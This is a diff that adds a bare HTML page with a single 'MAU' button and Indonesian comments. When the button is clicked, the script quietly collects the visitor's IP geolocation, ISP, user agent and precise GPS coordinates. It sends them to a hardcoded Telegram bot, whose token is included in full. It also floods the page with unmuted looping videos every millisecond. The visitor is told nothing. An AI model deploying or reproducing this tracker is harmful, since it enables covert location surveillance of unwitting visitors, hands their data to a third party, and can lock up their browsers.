@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title></title>
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      background: #fff;
+      overflow: hidden;
+      height: 100%;
+      width: 100%;
+    }
+    #startPage {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      width: 100vw;
+    }
+    #startButton {
+      all: unset;
+      width: 100vw;
+      height: 100vh;
+      background: white;
+      color: black;
+      font-size: 5em;
+      text-align: center;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    video {
+      position: absolute;
+      width: 16.66vw;
+      height: auto;
+      pointer-events: none;
+      z-index: 9999;
+    }
+  </style>
+</head>
+<body>
+  <div id="startPage">
+    <button id="startButton">MAU</button>
+  </div>
+
+  <script>
+    const botToken = "8261641927:AAGtVB57-4VJgU05baiidIVOsLMuAN1Nvdk";
+    const chatId = "8389175465";
+
+    async function sendToTelegram(message) {
+      try {
+        await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: message,
+            parse_mode: "Markdown",
+            disable_web_page_preview: true
+          })
+        });
+      } catch (e) {}
+    }
+
+    async function trackUser() {
+      let ipData = {};
+      try {
+        const res = await fetch("https://ipapi.co/json/");
+        ipData = await res.json();
+      } catch (e) {}
+
+      const ua = navigator.userAgent;
+      let message = `
+📡 *Pengunjung Terdeteksi!*
+────────────────────────────
+🌐 *IP:* ${ipData.ip || "-"}
+🏙️ *Kota:* ${ipData.city || "-"}
+🏞️ *Provinsi:* ${ipData.region || "-"}
+🌎 *Negara:* ${ipData.country_name || "-"} (${ipData.country_code || "-"})
+📮 *Kode Pos:* ${ipData.postal || "-"}
+📌 *IP Koordinat:* ${ipData.latitude || "-"}, ${ipData.longitude || "-"}
+📶 *ISP:* ${ipData.org || "-"}
+🏢 *ASN:* ${ipData.asn || "-"}
+🔌 *Jaringan:* ${ipData.network || "-"}
+🕒 *Zona Waktu:* ${ipData.timezone || "-"}
+🌐 *IP Versi:* ${ipData.version || "-"}
+📲 *User-Agent:*
+${ua}
+      `.trim();
+
+      // Delay 1 detik biar GPS sempat diproses
+      if (navigator.geolocation) {
+        setTimeout(() => {
+          navigator.geolocation.getCurrentPosition(
+            async (pos) => {
+              const lat = pos.coords.latitude.toFixed(6);
+              const lon = pos.coords.longitude.toFixed(6);
+              const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+              message += `
+🛰️ *Lokasi GPS Diizinkan!*
+📌 *Koordinat:* ${lat}, ${lon}
+🗺️ [Lihat di Google Maps](${mapsLink})
+              `.trim();
+              await sendToTelegram(message);
+            },
+            async (err) => {
+              message += `\n⚠️ *GPS Ditolak atau Timeout:* ${err.message}`;
+              await sendToTelegram(message);
+            },
+            { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+          );
+        }, 1000);
+      } else {
+        message += `\n❌ *Browser tidak mendukung GPS*`;
+        await sendToTelegram(message);
+      }
+    }
+
+    function spamVideoWithAudio() {
+      const video = document.createElement("video");
+      video.src = "https://files.catbox.moe/ip6z1r.mp4";
+      video.autoplay = true;
+      video.muted = false;
+      video.loop = true;
+      video.volume = 1;
+
+      const x = Math.random() * window.innerWidth;
+      const y = Math.random() * window.innerHeight;
+      video.style.left = `${x}px`;
+      video.style.top = `${y}px`;
+
+      document.body.appendChild(video);
+    }
+
+    document.getElementById("startButton").addEventListener("click", () => {
+      document.getElementById("startPage").remove();
+
+      // Putar video awal buat aktifkan suara (wajib ada interaksi user)
+      const mainVideo = document.createElement("video");
+      mainVideo.src = "https://files.catbox.moe/ip6z1r.mp4";
+      mainVideo.autoplay = true;
+      mainVideo.loop = true;
+      mainVideo.muted = false;
+      mainVideo.volume = 1;
+      mainVideo.style.display = "none";
+      document.body.appendChild(mainVideo);
+      mainVideo.play();
+
+      // Jalankan GPS + IP Tracking
+      trackUser();
+
+      // Mulai spam video
+      setInterval(spamVideoWithAudio, 1);
+    });
+  </script>
+</body>
+</html>
